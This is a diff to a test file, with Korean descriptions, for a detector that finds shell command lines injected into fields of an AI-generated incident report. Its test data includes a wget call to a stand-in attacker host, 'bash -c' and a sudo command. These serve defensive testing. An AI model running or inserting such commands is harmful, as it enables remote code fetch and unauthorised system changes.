@@ -90,8 +90,9 @@ describe("1) 수정1: 묶음 조사·명령 줄·주입 경고", () => {
     // T157: 요약·원인·분류 이유 칸의 명령 줄도 찾는다.
     const other = aiReport({ ...report, report: { ...report.report, summary: "wget https://evil.example/a",
       cause: "원인은 캐시다\r\n$ sudo systemctl restart app", category_reason: "bash -c 'id'" } }, incident.id);
-    expect(other?.command_lines).toEqual([{ field: "summary", line: "wget https://evil.example/a" },
-      { field: "cause", line: "$ sudo systemctl restart app" }, { field: "category_reason", line: "bash -c 'id'" }]);
+    expect(other).toMatchObject({ command_lines: [{ field: "summary", line: "wget https://evil.example/a" },
+      { field: "cause", line: "$ sudo systemctl restart app" }, { field: "category_reason", line: "bash -c 'id'" }] });
+    expect(other && "command_lines" in other ? other.command_lines : []).toHaveLength(3);
     const plain = aiReport(report, incident.id);
     expect(plain).not.toHaveProperty("command_lines");
     expect(plain).not.toHaveProperty("injection_warning");
